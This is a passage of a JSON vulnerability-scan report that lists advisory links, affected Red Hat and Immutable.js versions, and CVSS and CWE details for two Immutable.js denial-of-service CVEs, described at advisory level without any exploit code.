-                        "source": "0b0ca135-0b70-47e7-9f44-1890c2a1c46c"
-,"url": "https:\/\/access.redhat.com\/errata\/RHSA-2026:7329","name": "VENDOR_ADVISORY"                    }, {
-                        "source": "0b0ca135-0b70-47e7-9f44-1890c2a1c46c"
-,"url": "https:\/\/access.redhat.com\/errata\/RHSA-2026:13791","name": "VENDOR_ADVISORY"                    }, {
-                        "source": "0b0ca135-0b70-47e7-9f44-1890c2a1c46c"
-,"url": "https:\/\/access.redhat.com\/errata\/RHSA-2026:36651","name": "VENDOR_ADVISORY"                    }, {
-                        "source": "0b0ca135-0b70-47e7-9f44-1890c2a1c46c"
-,"url": "https:\/\/access.redhat.com\/errata\/RHSA-2026:8218","name": "VENDOR_ADVISORY"                    }, {
-                        "source": "0b0ca135-0b70-47e7-9f44-1890c2a1c46c"
-,"url": "https:\/\/access.redhat.com\/errata\/RHSA-2026:19375","name": "VENDOR_ADVISORY"                    }, {
-                        "source": "0b0ca135-0b70-47e7-9f44-1890c2a1c46c"
-,"url": "https:\/\/access.redhat.com\/errata\/RHSA-2026:20042","name": "VENDOR_ADVISORY"                    }, {
-                        "source": "0b0ca135-0b70-47e7-9f44-1890c2a1c46c"
-,"url": "https:\/\/access.redhat.com\/errata\/RHSA-2026:40118","name": "VENDOR_ADVISORY"                    }, {
-                        "source": "0b0ca135-0b70-47e7-9f44-1890c2a1c46c"
-,"url": "https:\/\/access.redhat.com\/errata\/RHSA-2026:8493","name": "VENDOR_ADVISORY"                    }, {
-                        "source": "0b0ca135-0b70-47e7-9f44-1890c2a1c46c"
-,"url": "https:\/\/access.redhat.com\/errata\/RHSA-2026:20088","name": "VENDOR_ADVISORY"                    }, {
-                        "source": "0b0ca135-0b70-47e7-9f44-1890c2a1c46c"
-,"url": "https:\/\/access.redhat.com\/errata\/RHSA-2026:22465","name": "VENDOR_ADVISORY"                    }, {
-                        "source": "0b0ca135-0b70-47e7-9f44-1890c2a1c46c"
-,"url": "https:\/\/access.redhat.com\/errata\/RHSA-2026:28964","name": "VENDOR_ADVISORY"                    }, {
-                        "source": "0b0ca135-0b70-47e7-9f44-1890c2a1c46c"
-,"url": "https:\/\/access.redhat.com\/errata\/RHSA-2026:26225","name": "VENDOR_ADVISORY"                    }, {
-                        "source": "0b0ca135-0b70-47e7-9f44-1890c2a1c46c"
-,"url": "https:\/\/access.redhat.com\/errata\/RHSA-2026:8491","name": "VENDOR_ADVISORY"                    }, {
-                        "source": "0b0ca135-0b70-47e7-9f44-1890c2a1c46c"
-,"url": "https:\/\/access.redhat.com\/errata\/RHSA-2026:29857","name": "VENDOR_ADVISORY"                    }, {
-                        "source": "0b0ca135-0b70-47e7-9f44-1890c2a1c46c"
-,"url": "https:\/\/access.redhat.com\/errata\/RHSA-2026:11858","name": "VENDOR_ADVISORY"                    }, {
-                        "source": "0b0ca135-0b70-47e7-9f44-1890c2a1c46c"
-,"url": "https:\/\/access.redhat.com\/errata\/RHSA-2026:11217","name": "VENDOR_ADVISORY"                    }, {
-                        "source": "0b0ca135-0b70-47e7-9f44-1890c2a1c46c"
-,"url": "https:\/\/access.redhat.com\/errata\/RHSA-2026:8490","name": "VENDOR_ADVISORY"                    }, {
-                        "source": "0b0ca135-0b70-47e7-9f44-1890c2a1c46c"
-,"url": "https:\/\/access.redhat.com\/errata\/RHSA-2026:20041","name": "VENDOR_ADVISORY"                    }, {
-                        "source": "0b0ca135-0b70-47e7-9f44-1890c2a1c46c"
-,"url": "https:\/\/access.redhat.com\/errata\/RHSA-2026:6428","name": "VENDOR_ADVISORY"                    }, {
-                        "source": "0b0ca135-0b70-47e7-9f44-1890c2a1c46c"
-,"url": "https:\/\/access.redhat.com\/errata\/RHSA-2026:11414","name": "VENDOR_ADVISORY"                    }, {
-                        "source": "0b0ca135-0b70-47e7-9f44-1890c2a1c46c"
-,"url": "https:\/\/access.redhat.com\/errata\/RHSA-2026:40022","name": "VENDOR_ADVISORY"                    }, {
-                        "source": "0b0ca135-0b70-47e7-9f44-1890c2a1c46c"
-,"url": "https:\/\/access.redhat.com\/errata\/RHSA-2026:21703","name": "VENDOR_ADVISORY"                    }, {
-                        "source": "0b0ca135-0b70-47e7-9f44-1890c2a1c46c"
-,"url": "https:\/\/access.redhat.com\/errata\/RHSA-2026:36882","name": "VENDOR_ADVISORY"                    }, {
-                        "source": "0b0ca135-0b70-47e7-9f44-1890c2a1c46c"
-,"url": "https:\/\/access.redhat.com\/errata\/RHSA-2026:8483","name": "VENDOR_ADVISORY"                    }, {
-                        "source": "0b0ca135-0b70-47e7-9f44-1890c2a1c46c"
-,"url": "https:\/\/access.redhat.com\/errata\/RHSA-2026:23246","name": "VENDOR_ADVISORY"                    }, {
-                        "source": "0b0ca135-0b70-47e7-9f44-1890c2a1c46c"
-,"url": "https:\/\/access.redhat.com\/errata\/RHSA-2026:40945","name": "VENDOR_ADVISORY"                    }, {
-                        "source": "0b0ca135-0b70-47e7-9f44-1890c2a1c46c"
-,"url": "https:\/\/access.redhat.com\/errata\/RHSA-2026:24977","name": "VENDOR_ADVISORY"                    }, {
-                        "source": "0b0ca135-0b70-47e7-9f44-1890c2a1c46c"
-,"url": "https:\/\/access.redhat.com\/errata\/RHSA-2026:40984","name": "VENDOR_ADVISORY"                    }, {
-                        "source": "0b0ca135-0b70-47e7-9f44-1890c2a1c46c"
-,"url": "https:\/\/access.redhat.com\/errata\/RHSA-2026:8484","name": "VENDOR_ADVISORY"                    }, {
-                        "source": "0b0ca135-0b70-47e7-9f44-1890c2a1c46c"
-,"url": "https:\/\/access.redhat.com\/errata\/RHSA-2026:13847","name": "VENDOR_ADVISORY"                    }, {
-                        "source": "0b0ca135-0b70-47e7-9f44-1890c2a1c46c"
-,"url": "https:\/\/access.redhat.com\/errata\/RHSA-2026:29864","name": "VENDOR_ADVISORY"                    }, {
-                        "source": "0b0ca135-0b70-47e7-9f44-1890c2a1c46c"
-,"url": "https:\/\/access.redhat.com\/errata\/RHSA-2026:26232","name": "VENDOR_ADVISORY"                    }, {
-                        "source": "0b0ca135-0b70-47e7-9f44-1890c2a1c46c"
-,"url": "https:\/\/access.redhat.com\/errata\/RHSA-2026:28893","name": "VENDOR_ADVISORY"                    }, {
-                        "source": "0b0ca135-0b70-47e7-9f44-1890c2a1c46c"
-,"url": "https:\/\/access.redhat.com\/errata\/RHSA-2026:34100","name": "VENDOR_ADVISORY"                    }, {
-                        "source": "0b0ca135-0b70-47e7-9f44-1890c2a1c46c"
-,"url": "https:\/\/access.redhat.com\/errata\/RHSA-2026:34342","name": "VENDOR_ADVISORY"                    }, {
-                        "source": "0b0ca135-0b70-47e7-9f44-1890c2a1c46c"
-,"url": "https:\/\/bugzilla.redhat.com\/show_bug.cgi?id=2445291","name": "ISSUE_TRACKING,VENDOR_ADVISORY"                    }, {
-                        "source": "0b0ca135-0b70-47e7-9f44-1890c2a1c46c"
-,"url": "https:\/\/access.redhat.com\/errata\/RHSA-2026:12118","name": "VENDOR_ADVISORY"                    }, {
-                        "source": "0b0ca135-0b70-47e7-9f44-1890c2a1c46c"
-,"url": "https:\/\/security.access.redhat.com\/data\/csaf\/v2\/vex\/2026\/cve-2026-29063.json","name": "VENDOR_ADVISORY"                    }, {
-                        "source": "security-advisories@github.com"
-,"url": "https:\/\/github.com\/immutable-js\/immutable-js\/security\/advisories\/GHSA-wf6x-7x77-mvgw","name": "EXPLOIT,VENDOR_ADVISORY"                    }, {
-                        "source": "0b0ca135-0b70-47e7-9f44-1890c2a1c46c"
-,"url": "https:\/\/access.redhat.com\/errata\/RHSA-2026:11070","name": "VENDOR_ADVISORY"                    }, {
-                        "source": "0b0ca135-0b70-47e7-9f44-1890c2a1c46c"
-,"url": "https:\/\/access.redhat.com\/errata\/RHSA-2026:9848","name": "VENDOR_ADVISORY"                    }, {
-                        "source": "0b0ca135-0b70-47e7-9f44-1890c2a1c46c"
-,"url": "https:\/\/access.redhat.com\/errata\/RHSA-2026:34099","name": "VENDOR_ADVISORY"                    }, {
-                        "source": "0b0ca135-0b70-47e7-9f44-1890c2a1c46c"
-,"url": "https:\/\/access.redhat.com\/errata\/RHSA-2026:41944","name": "VENDOR_ADVISORY"                    }, {
-                        "source": "security-advisories@github.com"
-,"url": "https:\/\/github.com\/immutable-js\/immutable-js\/releases\/tag\/v3.8.3","name": "RELEASE_NOTES"                    }, {
-                        "source": "0b0ca135-0b70-47e7-9f44-1890c2a1c46c"
-,"url": "https:\/\/access.redhat.com\/errata\/RHSA-2026:41941","name": "VENDOR_ADVISORY"                    }, {
-                        "source": "0b0ca135-0b70-47e7-9f44-1890c2a1c46c"
-,"url": "https:\/\/access.redhat.com\/errata\/RHSA-2026:11916","name": "VENDOR_ADVISORY"                    }, {
-                        "source": "0b0ca135-0b70-47e7-9f44-1890c2a1c46c"
-,"url": "https:\/\/access.redhat.com\/errata\/RHSA-2026:6926","name": "VENDOR_ADVISORY"                    }, {
-                        "source": "0b0ca135-0b70-47e7-9f44-1890c2a1c46c"
-,"url": "https:\/\/access.redhat.com\/security\/cve\/CVE-2026-29063","name": "VENDOR_ADVISORY"                    }, {
-                        "source": "0b0ca135-0b70-47e7-9f44-1890c2a1c46c"
-,"url": "https:\/\/access.redhat.com\/errata\/RHSA-2026:19712","name": "VENDOR_ADVISORY"                    }, {
-                        "source": "0b0ca135-0b70-47e7-9f44-1890c2a1c46c"
-,"url": "https:\/\/access.redhat.com\/errata\/RHSA-2026:13853","name": "VENDOR_ADVISORY"                    }                ],
-                "vulnerableSoftware": [
- {
-                        "software": { 
-                            "id":"cpe:2.3:a:immutable-js:immutable:*:*:*:*:*:node.js:*:*"
-,"versionStartIncluding":"3.0.0","versionEndExcluding":"3.8.3"                        }
-                    }, {
-                        "software": { 
-                            "id":"cpe:2.3:a:immutable-js:immutable:*:*:*:*:*:node.js:*:*"
-,"versionStartIncluding":"4.0.0","versionEndExcluding":"4.3.8"                        }
-                    }, {
-                        "software": { 
-                            "id":"cpe:2.3:a:immutable-js:immutable:*:*:*:*:*:node.js:*:*"
-,"vulnerabilityIdMatched":"true","versionStartIncluding":"5.0.0","versionEndExcluding":"5.1.5"                        }
-                    }, {
-                        "software": { 
-                            "id":"cpe:2.3:a:redhat:3scale_api_management_platform:2.0:*:*:*:*:*:*:*"
-                        }
-                    }, {
-                        "software": { 
-                            "id":"cpe:2.3:a:redhat:advanced_cluster_management_for_kubernetes:*:*:*:*:*:*:*:*"
-,"versionStartIncluding":"2.14","versionEndExcluding":"2.14.3"                        }
-                    }, {
-                        "software": { 
-                            "id":"cpe:2.3:a:redhat:advanced_cluster_management_for_kubernetes:*:*:*:*:*:*:*:*"
-,"versionStartIncluding":"2.15","versionEndExcluding":"2.15.2"                        }
-                    }, {
-                        "software": { 
-                            "id":"cpe:2.3:a:redhat:advanced_cluster_management_for_kubernetes:*:*:*:*:*:*:*:*"
-,"versionStartIncluding":"2.16","versionEndExcluding":"2.16.1"                        }
-                    }, {
-                        "software": { 
-                            "id":"cpe:2.3:a:redhat:advanced_cluster_security:*:*:*:*:*:*:*:*"
-,"versionStartIncluding":"4.8.0","versionEndExcluding":"4.8.11"                        }
-                    }, {
-                        "software": { 
-                            "id":"cpe:2.3:a:redhat:advanced_cluster_security:*:*:*:*:*:*:*:*"
-,"versionStartIncluding":"4.9.0","versionEndExcluding":"4.9.6"                        }
-                    }, {
-                        "software": { 
-                            "id":"cpe:2.3:a:redhat:ansible_automation_platform:2.0:*:*:*:*:*:*:*"
-                        }
-                    }, {
-                        "software": { 
-                            "id":"cpe:2.3:a:redhat:build_of_apicurio_registry:2.0:*:*:*:*:*:*:*"
-                        }
-                    }, {
-                        "software": { 
-                            "id":"cpe:2.3:a:redhat:connectivity_link:1.0:*:*:*:*:*:*:*"
-                        }
-                    }, {
-                        "software": { 
-                            "id":"cpe:2.3:a:redhat:developer_hub:*:*:*:*:*:*:*:*"
-,"versionStartIncluding":"1.8.0","versionEndExcluding":"1.8.6"                        }
-                    }, {
-                        "software": { 
-                            "id":"cpe:2.3:a:redhat:developer_hub:*:*:*:*:*:*:*:*"
-,"versionStartIncluding":"1.9.0","versionEndExcluding":"1.9.4"                        }
-                    }, {
-                        "software": { 
-                            "id":"cpe:2.3:a:redhat:discovery:2.0:*:*:*:*:*:*:*"
-                        }
-                    }, {
-                        "software": { 
-                            "id":"cpe:2.3:a:redhat:edge_manager:*:*:*:*:*:*:*:*"
-,"versionStartIncluding":"1.0","versionEndExcluding":"1.0.3"                        }
-                    }, {
-                        "software": { 
-                            "id":"cpe:2.3:a:redhat:edge_manager:*:*:*:*:*:*:*:*"
-,"versionStartIncluding":"1.1","versionEndExcluding":"1.1.3"                        }
-                    }, {
-                        "software": { 
-                            "id":"cpe:2.3:a:redhat:logging_subsystem_for_red_hat_openshift:-:*:*:*:*:*:*:*"
-                        }
-                    }, {
-                        "software": { 
-                            "id":"cpe:2.3:a:redhat:migration_toolkit:1.8:*:*:*:*:*:*:*"
-                        }
-                    }, {
-                        "software": { 
-                            "id":"cpe:2.3:a:redhat:migration_toolkit_for_virtualization:2.9.0:*:*:*:*:*:*:*"
-                        }
-                    }, {
-                        "software": { 
-                            "id":"cpe:2.3:a:redhat:migration_toolkit_for_virtualization:2.10.0:*:*:*:*:*:*:*"
-                        }
-                    }, {
-                        "software": { 
-                            "id":"cpe:2.3:a:redhat:multicluster_engine_for_kubernetes:*:*:*:*:*:*:*:*"
-,"versionStartIncluding":"2.10","versionEndExcluding":"2.10.2"                        }
-                    }, {
-                        "software": { 
-                            "id":"cpe:2.3:a:redhat:multicluster_engine_for_kubernetes:*:*:*:*:*:*:*:*"
-,"versionStartIncluding":"2.11","versionEndExcluding":"2.11.1"                        }
-                    }, {
-                        "software": { 
-                            "id":"cpe:2.3:a:redhat:multicluster_engine_for_kubernetes:*:*:*:*:*:*:*:*"
-,"versionStartIncluding":"2.6","versionEndExcluding":"2.6.10"                        }
-                    }, {
-                        "software": { 
-                            "id":"cpe:2.3:a:redhat:multicluster_engine_for_kubernetes:*:*:*:*:*:*:*:*"
-,"versionStartIncluding":"2.7","versionEndExcluding":"2.7.10"                        }
-                    }, {
-                        "software": { 
-                            "id":"cpe:2.3:a:redhat:multicluster_engine_for_kubernetes:*:*:*:*:*:*:*:*"
-,"versionStartIncluding":"2.8","versionEndExcluding":"2.8.5"                        }
-                    }, {
-                        "software": { 
-                            "id":"cpe:2.3:a:redhat:multicluster_engine_for_kubernetes:*:*:*:*:*:*:*:*"
-,"versionStartIncluding":"2.9","versionEndExcluding":"2.9.3"                        }
-                    }, {
-                        "software": { 
-                            "id":"cpe:2.3:a:redhat:network_observability_operator:1.11.0:*:*:*:*:*:*:*"
-                        }
-                    }, {
-                        "software": { 
-                            "id":"cpe:2.3:a:redhat:network_observability_operator:1.12.3:*:*:*:*:*:*:*"
-                        }
-                    }, {
-                        "software": { 
-                            "id":"cpe:2.3:a:redhat:openshift_cluster_observability_operator:1.5.3:*:*:*:*:*:*:*"
-                        }
-                    }, {
-                        "software": { 
-                            "id":"cpe:2.3:a:redhat:openshift_container_platform:*:*:*:*:*:*:*:*"
-,"versionStartIncluding":"4.12","versionEndExcluding":"4.12.93"                        }
-                    }, {
-                        "software": { 
-                            "id":"cpe:2.3:a:redhat:openshift_container_platform:*:*:*:*:*:*:*:*"
-,"versionStartIncluding":"4.13","versionEndExcluding":"4.13.69"                        }
-                    }, {
-                        "software": { 
-                            "id":"cpe:2.3:a:redhat:openshift_container_platform:*:*:*:*:*:*:*:*"
-,"versionStartIncluding":"4.14","versionEndExcluding":"4.14.68"                        }
-                    }, {
-                        "software": { 
-                            "id":"cpe:2.3:a:redhat:openshift_container_platform:*:*:*:*:*:*:*:*"
-,"versionStartIncluding":"4.15","versionEndExcluding":"4.15.66"                        }
-                    }, {
-                        "software": { 
-                            "id":"cpe:2.3:a:redhat:openshift_container_platform:*:*:*:*:*:*:*:*"
-,"versionStartIncluding":"4.16","versionEndExcluding":"4.16.63"                        }
-                    }, {
-                        "software": { 
-                            "id":"cpe:2.3:a:redhat:openshift_container_platform:*:*:*:*:*:*:*:*"
-,"versionStartIncluding":"4.17","versionEndExcluding":"4.17.54"                        }
-                    }, {
-                        "software": { 
-                            "id":"cpe:2.3:a:redhat:openshift_container_platform:*:*:*:*:*:*:*:*"
-,"versionStartIncluding":"4.18","versionEndExcluding":"4.18.39"                        }
-                    }, {
-                        "software": { 
-                            "id":"cpe:2.3:a:redhat:openshift_container_platform:*:*:*:*:*:*:*:*"
-,"versionStartIncluding":"4.19","versionEndExcluding":"4.19.32"                        }
-                    }, {
-                        "software": { 
-                            "id":"cpe:2.3:a:redhat:openshift_container_platform:*:*:*:*:*:*:*:*"
-,"versionStartIncluding":"4.20","versionEndExcluding":"4.20.23"                        }
-                    }, {
-                        "software": { 
-                            "id":"cpe:2.3:a:redhat:openshift_container_platform:*:*:*:*:*:*:*:*"
-,"versionStartIncluding":"4.21","versionEndExcluding":"4.21.17"                        }
-                    }, {
-                        "software": { 
-                            "id":"cpe:2.3:a:redhat:openshift_container_platform:4.0:*:*:*:*:*:*:*"
-                        }
-                    }, {
-                        "software": { 
-                            "id":"cpe:2.3:a:redhat:openshift_data_foundation:*:*:*:*:*:*:*:*"
-,"versionStartIncluding":"4.18","versionEndExcluding":"4.18.25"                        }
-                    }, {
-                        "software": { 
-                            "id":"cpe:2.3:a:redhat:openshift_data_foundation:*:*:*:*:*:*:*:*"
-,"versionStartIncluding":"4.19","versionEndExcluding":"4.19.20"                        }
-                    }, {
-                        "software": { 
-                            "id":"cpe:2.3:a:redhat:openshift_data_foundation:*:*:*:*:*:*:*:*"
-,"versionStartIncluding":"4.20","versionEndExcluding":"4.20.15"                        }
-                    }, {
-                        "software": { 
-                            "id":"cpe:2.3:a:redhat:openshift_data_foundation:4.17:*:*:*:*:*:*:*"
-                        }
-                    }, {
-                        "software": { 
-                            "id":"cpe:2.3:a:redhat:openshift_gitops:-:*:*:*:*:*:*:*"
-                        }
-                    }, {
-                        "software": { 
-                            "id":"cpe:2.3:a:redhat:openshift_lightspeed:-:*:*:*:*:*:*:*"
-                        }
-                    }, {
-                        "software": { 
-                            "id":"cpe:2.3:a:redhat:openshift_pipelines:*:*:*:*:*:*:*:*"
-,"versionStartIncluding":"1.20","versionEndExcluding":"1.20.5"                        }
-                    }, {
-                        "software": { 
-                            "id":"cpe:2.3:a:redhat:openshift_service_mesh:2.6:*:*:*:*:*:*:*"
-                        }
-                    }, {
-                        "software": { 
-                            "id":"cpe:2.3:a:redhat:openshift_service_mesh:3.0:*:*:*:*:*:*:*"
-                        }
-                    }, {
-                        "software": { 
-                            "id":"cpe:2.3:a:redhat:openshift_service_mesh:3.1:*:*:*:*:*:*:*"
-                        }
-                    }, {
-                        "software": { 
-                            "id":"cpe:2.3:a:redhat:openshift_service_mesh:3.2:*:*:*:*:*:*:*"
-                        }
-                    }, {
-                        "software": { 
-                            "id":"cpe:2.3:a:redhat:openshift_service_mesh:3.3:*:*:*:*:*:*:*"
-                        }
-                    }, {
-                        "software": { 
-                            "id":"cpe:2.3:a:redhat:openshift_virtualization:4:*:*:*:*:*:*:*"
-                        }
-                    }, {
-                        "software": { 
-                            "id":"cpe:2.3:a:redhat:quay:*:*:*:*:*:*:*:*"
-,"versionStartIncluding":"3.10.0","versionEndExcluding":"3.10.21"                        }
-                    }, {
-                        "software": { 
-                            "id":"cpe:2.3:a:redhat:quay:*:*:*:*:*:*:*:*"
-,"versionStartIncluding":"3.12.0","versionEndExcluding":"3.12.16"                        }
-                    }, {
-                        "software": { 
-                            "id":"cpe:2.3:a:redhat:quay:*:*:*:*:*:*:*:*"
-,"versionStartIncluding":"3.15.0","versionEndExcluding":"3.15.4"                        }
-                    }, {
-                        "software": { 
-                            "id":"cpe:2.3:a:redhat:quay:*:*:*:*:*:*:*:*"
-,"versionStartIncluding":"3.16.0","versionEndExcluding":"3.16.4"                        }
-                    }, {
-                        "software": { 
-                            "id":"cpe:2.3:a:redhat:quay:*:*:*:*:*:*:*:*"
-,"versionStartIncluding":"3.17.0","versionEndExcluding":"3.17.2"                        }
-                    }, {
-                        "software": { 
-                            "id":"cpe:2.3:a:redhat:quay:*:*:*:*:*:*:*:*"
-,"versionStartIncluding":"3.9.0","versionEndExcluding":"3.9.20"                        }
-                    }, {
-                        "software": { 
-                            "id":"cpe:2.3:a:redhat:quay:3.18.0:*:*:*:*:*:*:*"
-                        }
-                    }, {
-                        "software": { 
-                            "id":"cpe:2.3:a:redhat:satellite:6.0:*:*:*:*:*:*:*"
-                        }
-                    }, {
-                        "software": { 
-                            "id":"cpe:2.3:a:redhat:satellite:6.18:*:*:*:*:*:*:*"
-                        }
-                    }, {
-                        "software": { 
-                            "id":"cpe:2.3:a:redhat:self-service_automation_portal:2.0:*:*:*:*:*:*:*"
-                        }
-                    }                ]
-                }, {
-                "source": "NVD",
-                "name": "CVE-2026-59879",
-                    "severity" : "HIGH",
-                    "cvssv3": {
-                        "baseScore": 7.5
-                        ,"attackVector": "NETWORK"
-                        ,"attackComplexity": "LOW"
-                        ,"privilegesRequired": "NONE"
-                        ,"userInteraction": "NONE"
-                        ,"scope": "UNCHANGED"
-                        ,"confidentialityImpact": "NONE"
-                        ,"integrityImpact": "NONE"
-                        ,"availabilityImpact": "HIGH"
-                        ,"baseSeverity": "HIGH"
-,"exploitabilityScore": "3.9","impactScore": "3.6","version": "3.1"                    },
-                    "cvssv4": {
-                        "vectorString": "CVSS:4.0\/AV:N\/AC:L\/AT:N\/PR:N\/UI:N\/VC:N\/VI:N\/VA:H\/SC:N\/SI:N\/SA:N\/E:X\/CR:X\/IR:X\/AR:X\/MAV:X\/MAC:X\/MAT:X\/MPR:X\/MUI:X\/MVC:X\/MVI:X\/MVA:X\/MSC:X\/MSI:X\/MSA:X\/S:X\/AU:X\/R:X\/V:X\/RE:X\/U:X"
-                        ,"source": "security-advisories@github.com"
-                        ,"type": "Secondary"
-                        ,"version": "4.0"
-                        ,"attackVector": "NETWORK"
-                        ,"attackComplexity": "LOW"
-                        ,"attackRequirements": "NONE"
-                        ,"privilegesRequired": "NONE"
-                        ,"userInteraction": "NONE"
-                        ,"vulnerableSystemConfidentiality": "NONE"
-                        ,"vulnerableSystemIntegrity": "NONE"
-                        ,"vulnerableSystemAvailability": "HIGH"
-                        ,"subsequentSystemConfidentiality": "NONE"
-                        ,"subsequentSystemIntegrity": "NONE"
-                        ,"subsequentSystemAvailability": "NONE"
-                        ,"exploitMaturity": "NOT_DEFINED"
-                        ,"confidentialityRequirements": "NOT_DEFINED"
-                        ,"integrityRequirements": "NOT_DEFINED"
-                        ,"availabilityRequirements": "NOT_DEFINED"
-                        ,"modifiedAttackVector": "NOT_DEFINED"
-                        ,"modifiedAttackComplexity": "NOT_DEFINED"
-                        ,"modifiedAttackRequirements": "NOT_DEFINED"
-                        ,"modifiedPrivilegesRequired": "NOT_DEFINED"
-                        ,"modifiedUserInteraction": "NOT_DEFINED"
-                        ,"modifiedVulnerableSystemConfidentiality": "NOT_DEFINED"
-                        ,"modifiedVulnerableSystemIntegrity": "NOT_DEFINED"
-                        ,"modifiedVulnerableSystemAvailability": "NOT_DEFINED"
-                        ,"modifiedSubsequentSystemConfidentiality": "NOT_DEFINED"
-                        ,"modifiedSubsequentSystemIntegrity": "NOT_DEFINED"
-                        ,"modifiedSubsequentSystemAvailability": "NOT_DEFINED"
-                        ,"safety": "NOT_DEFINED"
-                        ,"automatable": "NOT_DEFINED"
-                        ,"recovery": "NOT_DEFINED"
-                        ,"valueDensity": "NOT_DEFINED"
-                        ,"vulnerabilityResponseEffort": "NOT_DEFINED"
-                        ,"providerUrgency": "NOT_DEFINED"
-                        ,"baseScore": 8.7
-                        ,"baseSeverity": "HIGH"
-                    },
-                    "cwes": [
-                        "CWE-400",                        "CWE-190",                        "CWE-1284",                        "CWE-835"                    ],
-                "description": "Immutable.js provides many Persistent Immutable data structures. Prior to 4.3.9 and 5.1.8, List#set, List#setSize, List#setIn, List#updateIn, and the functional set, setIn, and updateIn mishandle an index or size in the range 2 ** 30 to 2 ** 31 in setListBounds in src\/List.js, causing an empty List to enter an uncatchable infinite loop, a populated List to allocate without bound until process abort, or setSize to silently wrap large values. This issue is fixed in versions 4.3.9 and 5.1.8.",
-                "notes": "",
-                "references": [
- {
-                        "source": "security-advisories@github.com"
-,"url": "https:\/\/github.com\/immutable-js\/immutable-js\/commit\/a1a1ee412dcaa380ab325196283d06594ffe4b84","name": "PATCH"                    }, {
-                        "source": "security-advisories@github.com"
-,"url": "https:\/\/github.com\/immutable-js\/immutable-js\/releases\/tag\/v4.3.9","name": "PRODUCT,RELEASE_NOTES"                    }, {
-                        "source": "security-advisories@github.com"
-,"url": "https:\/\/github.com\/immutable-js\/immutable-js\/releases\/tag\/v5.1.8","name": "PRODUCT,RELEASE_NOTES"                    }, {
-                        "source": "security-advisories@github.com"
-,"url": "https:\/\/github.com\/immutable-js\/immutable-js\/security\/advisories\/GHSA-v56q-mh7h-f735","name": "EXPLOIT,MITIGATION,VENDOR_ADVISORY"                    }, {
-                        "source": "security-advisories@github.com"
-,"url": "https:\/\/github.com\/immutable-js\/immutable-js\/commit\/f0bc997d8eb9886aff2236635aa210a95a04304a","name": "PATCH"                    }, {
-                        "source": "134c704f-9b21-4f2e-91b3-4a467353bcc0"
-,"url": "https:\/\/github.com\/immutable-js\/immutable-js\/security\/advisories\/GHSA-v56q-mh7h-f735","name": "EXPLOIT,MITIGATION,VENDOR_ADVISORY"                    }                ],
-                "vulnerableSoftware": [
- {
-                        "software": { 
-                            "id":"cpe:2.3:a:immutable-js:immutable:*:*:*:*:*:node.js:*:*"
-,"versionEndExcluding":"4.3.9"                        }
-                    }, {
-                        "software": { 
-                            "id":"cpe:2.3:a:immutable-js:immutable:*:*:*:*:*:node.js:*:*"
-,"vulnerabilityIdMatched":"true","versionStartIncluding":"5.0.0","versionEndExcluding":"5.1.8"                        }
-                    }                ]
-                }, {
-                "source": "NVD",
-                "name": "CVE-2026-59880",
-                    "severity" : "HIGH",
-                    "cvssv3": {
-                        "baseScore": 7.5
-                        ,"attackVector": "NETWORK"
-                        ,"attackComplexity": "LOW"
-                        ,"privilegesRequired": "NONE"
-                        ,"userInteraction": "NONE"
-                        ,"scope": "UNCHANGED"
-                        ,"confidentialityImpact": "NONE"
-                        ,"integrityImpact": "NONE"
-                        ,"availabilityImpact": "HIGH"
-                        ,"baseSeverity": "HIGH"
-,"exploitabilityScore": "3.9","impactScore": "3.6","version": "3.1"                    },
-                    "cvssv4": {
-                        "vectorString": "CVSS:4.0\/AV:N\/AC:L\/AT:N\/PR:N\/UI:N\/VC:N\/VI:N\/VA:H\/SC:N\/SI:N\/SA:N\/E:X\/CR:X\/IR:X\/AR:X\/MAV:X\/MAC:X\/MAT:X\/MPR:X\/MUI:X\/MVC:X\/MVI:X\/MVA:X\/MSC:X\/MSI:X\/MSA:X\/S:X\/AU:X\/R:X\/V:X\/RE:X\/U:X"
-                        ,"source": "security-advisories@github.com"
-                        ,"type": "Secondary"
-                        ,"version": "4.0"
-                        ,"attackVector": "NETWORK"
-                        ,"attackComplexity": "LOW"
-                        ,"attackRequirements": "NONE"
-                        ,"privilegesRequired": "NONE"
-                        ,"userInteraction": "NONE"
-                        ,"vulnerableSystemConfidentiality": "NONE"
-                        ,"vulnerableSystemIntegrity": "NONE"
-                        ,"vulnerableSystemAvailability": "HIGH"
-                        ,"subsequentSystemConfidentiality": "NONE"
-                        ,"subsequentSystemIntegrity": "NONE"
-                        ,"subsequentSystemAvailability": "NONE"
-                        ,"exploitMaturity": "NOT_DEFINED"
-                        ,"confidentialityRequirements": "NOT_DEFINED"
-                        ,"integrityRequirements": "NOT_DEFINED"
-                        ,"availabilityRequirements": "NOT_DEFINED"
-                        ,"modifiedAttackVector": "NOT_DEFINED"
-                        ,"modifiedAttackComplexity": "NOT_DEFINED"
-                        ,"modifiedAttackRequirements": "NOT_DEFINED"
-                        ,"modifiedPrivilegesRequired": "NOT_DEFINED"
-                        ,"modifiedUserInteraction": "NOT_DEFINED"
-                        ,"modifiedVulnerableSystemConfidentiality": "NOT_DEFINED"
-                        ,"modifiedVulnerableSystemIntegrity": "NOT_DEFINED"
-                        ,"modifiedVulnerableSystemAvailability": "NOT_DEFINED"
-                        ,"modifiedSubsequentSystemConfidentiality": "NOT_DEFINED"
-                        ,"modifiedSubsequentSystemIntegrity": "NOT_DEFINED"
-                        ,"modifiedSubsequentSystemAvailability": "NOT_DEFINED"
-                        ,"safety": "NOT_DEFINED"
-                        ,"automatable": "NOT_DEFINED"
-                        ,"recovery": "NOT_DEFINED"
-                        ,"valueDensity": "NOT_DEFINED"
-                        ,"vulnerabilityResponseEffort": "NOT_DEFINED"
-                        ,"providerUrgency": "NOT_DEFINED"
-                        ,"baseScore": 8.7
-                        ,"baseSeverity": "HIGH"
-                    },
-                    "cwes": [
-                        "CWE-407"                    ],
-                "description": "Immutable.js provides many Persistent Immutable data structures. Prior to 4.3.9 and 5.1.8, Immutable.Map and Immutable.Set keep keys that share the same 32-bit hash in a HashCollisionNode collision bucket that is scanned linearly, allowing an attacker who controls keys inserted into a Map, such as through Immutable.Map(obj), Immutable.fromJS(obj), state.merge(userObject), or mergeDeep, to craft many colliding keys and degrade insertion and lookup to consume disproportionate CPU. This issue is fixed in versions 4.3.9 and 5.1.8.",
-                "notes": "",
-                "references": [
- {
-                        "source": "security-advisories@github.com"
-,"url": "https:\/\/github.com\/immutable-js\/immutable-js\/releases\/tag\/v4.3.9","name": "RELEASE_NOTES"                    }, {
-                        "source": "security-advisories@github.com"
